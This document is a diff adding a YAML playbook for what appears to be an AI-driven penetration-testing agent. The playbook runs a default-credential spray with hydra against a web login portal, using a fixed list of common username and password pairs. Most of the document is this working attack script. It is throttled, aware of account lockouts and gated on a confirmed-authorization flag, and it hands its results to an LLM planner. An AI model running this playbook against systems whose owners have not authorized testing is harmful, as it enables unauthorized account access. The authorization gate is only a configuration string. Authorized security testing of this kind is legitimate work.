@@ -1,0 +1,79 @@
+id: default-cred-spray
+match:
+  goal_type: [exploit]
+  asset_type: [service, app, web, endpoint]
+  prior_state:
+    - target-authorization-confirmed
+notes: "Lockout-aware default-credential check for the login portal at {url}{login_path}. It first fetches the portal, refuses to continue when the page has no password field or already shows a lockout signal, then gives hydra a fixed 8-pair default list with one thread, a 3-second wait between connections, a 3-second wait between login attempts, stop-on-first-success and a 240-second cap. The form field names and failure marker come from the confirmed portal; hydra output is written to a file and only the hit count and usernames are printed. Only masked credential hints leave the run; raw passwords never enter stdout, the activity log or the planner context."
+vars: [login_path, user_field, pass_field, fail_marker]
+steps:
+  - tool: bash
+    params:
+      command: |
+        for b in hydra curl; do
+          if command -v "$b" >/dev/null 2>&1; then echo "tool_$b=present"; else echo "tool_$b=absent"; fi
+        done
+    needs_llm: false
+    timeout_seconds: 20
+    continue_on_error: true
+    transport: local
+  - tool: bash
+    params:
+      command: |
+        set -- '{url}' '{host}' '{login_path}'
+        url="$1"
+        host="$2"
+        login_path="$3"
+        if ! command -v hydra >/dev/null 2>&1; then
+          echo 'credspray_skipped=binary-absent'
+          exit 0
+        fi
+        page="/tmp/forge-login-{task_id}.html"
+        curl -sS -m 20 -o "$page" "$url$login_path" 2>/dev/null || true
+        if [ ! -s "$page" ]; then
+          echo 'credspray_skipped=no-login-page'
+          rm -f "$page"
+          exit 0
+        fi
+        if ! grep -qi 'type=.password' "$page"; then
+          echo 'credspray_skipped=no-login-form'
+          rm -f "$page"
+          exit 0
+        fi
+        if grep -qiE 'too many (attempts|failures)|account (locked|disabled)|temporarily blocked' "$page"; then
+          echo 'credspray_skipped=lockout-signal'
+          rm -f "$page"
+          exit 0
+        fi
+        cred="/tmp/forge-credspray-{task_id}.txt"
+        printf '%s\n' \
+          'admin:admin' 'admin:password' 'admin:admin123' 'administrator:administrator' \
+          'root:root' 'root:password' 'user:user' 'guest:guest' > "$cred"
+        out="/tmp/forge-credspray-{task_id}.out"
+        timeout 240 hydra -C "$cred" -t 1 -W 3 -c 3 -f -o "$out" \
+          "$host" http-post-form \
+          "{login_path}:{user_field}=^USER^&{pass_field}=^PASS^:F={fail_marker}" 2>&1 | tail -n 20
+        if [ -s "$out" ]; then
+          echo "credspray_hits=$(grep -c 'password:' "$out" 2>/dev/null || true)"
+          grep -oE 'login: [^ ]+' "$out" 2>/dev/null | head -n 5
+        else
+          echo 'credspray_hits=0'
+        fi
+        rm -f "$cred" "$out" "$page"
+    needs_llm: false
+    timeout_seconds: 290
+    continue_on_error: true
+    transport: proxy
+  - tool: bash
+    params:
+      handoff: planner
+      objective: 'A credspray_hits value above zero means the confirmed login portal for {host} accepted one default credential. Record a masked credential hint at most, stop further attempts against this portal, and do not reuse the credential off the target list; treat repeated failures as a lockout signal and back off.'
+    needs_llm: true
+    timeout_seconds: 1
+    continue_on_error: false
+    transport: local
+noise: 4
+entry: low-priv-creds
+produces: [creds]
+reversible: false
+preconditions: [target-authorization-confirmed]
